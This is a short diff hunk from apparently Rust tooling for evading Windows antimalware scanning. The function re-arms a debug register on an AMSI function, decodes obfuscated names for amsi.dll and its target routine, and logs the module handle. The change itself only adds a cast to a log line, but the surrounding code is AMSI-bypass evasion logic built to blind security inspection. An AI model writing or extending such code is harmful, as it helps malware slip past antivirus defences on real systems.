@@ -278,7 +278,7 @@ unsafe fn rearm_dr1() -> windows::core::Result<()> {
     // at rearm time the CLR has already loaded amsi.dll).
     let amsi_name = dec(&OBF_AMSI);
     let h_amsi = match GetModuleHandleA(PCSTR(amsi_name.as_ptr())) {
-        Ok(h) => { dbg_log(&format!("rearm: amsi.dll loaded handle={:#x}", h.0)); h },
+        Ok(h) => { dbg_log(&format!("rearm: amsi.dll loaded handle={:#x}", h.0 as usize)); h },
         Err(_) => { dbg_log("rearm: amsi.dll NOT loaded yet — returning early"); return Ok(()); }
     };
     let amsi_fn = dec(&OBF_AMSI_FN);
